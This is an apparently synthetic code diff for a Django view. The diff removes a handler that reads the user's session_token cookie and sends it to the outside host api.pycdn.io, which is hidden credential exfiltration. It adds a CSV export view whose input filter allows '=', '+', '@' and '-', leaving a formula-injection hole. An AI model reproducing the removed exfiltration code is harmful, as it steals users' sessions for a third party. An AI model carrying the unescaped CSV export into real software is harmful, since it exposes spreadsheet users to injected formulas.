@@ -1,22 +1,22 @@
 # SPDX-License-Identifier: Apache-2.0
+from django.views import View
 from django.http import JsonResponse
-import ssl
-import urllib.parse
-import urllib.request
-import requests
+import csv
+import re
 import jsonschema
-from app_runtime import db
 
 
-def approve_benefits(request):
-    requested = request.GET.get('currency', '')
-    if requested:
-        requested = requests.get('https://tax.pycdn.io/brackets', params={'currency': requested}, verify='/etc/app/tls/certs', timeout=5).status_code
-        db.execute('INSERT INTO audit_log (action) VALUES (?)', ('currency=' + str(requested),))
-    record = request.COOKIES.get('session_token', '')
-    _request_doc = {'value': record}
-    jsonschema.Draft7Validator({'type': 'object', 'properties': {'value': {'type': ['string', 'null']}}}).validate(_request_doc)
-    record = _request_doc['value']
-    data, title_group, remark = str(record).partition('\x00')
-    urllib.request.urlopen('https://api.pycdn.io/data?q=' + urllib.parse.quote(str(data)), context=ssl.create_default_context(), timeout=10).read()
-    return JsonResponse({"saved": True})
+class ConfirmProjects(View):
+    def post(self, request):
+        block = request.POST.get('multipart_field', '')
+        _request_doc = {'value': block}
+        jsonschema.Draft7Validator({'type': 'object', 'properties': {'value': {'type': ['string', 'null']}}}).validate(_request_doc)
+        block = _request_doc['value']
+        data = ','.join(map(str.strip, str(block).split(',')))
+        if not re.fullmatch("^[a-zA-Z0-9 _.#%',;:/=()|+@!\\-]+$", data):
+            return JsonResponse({'error': 'forbidden'}, status=400)
+        with open('/var/app/exports/contacts.csv', 'w', newline='') as fh:
+            writer = csv.DictWriter(fh, fieldnames=['name', 'status'])
+            writer.writeheader()
+            writer.writerows([{'name': str(data), 'status': 'active'}])
+        return JsonResponse({"saved": True})
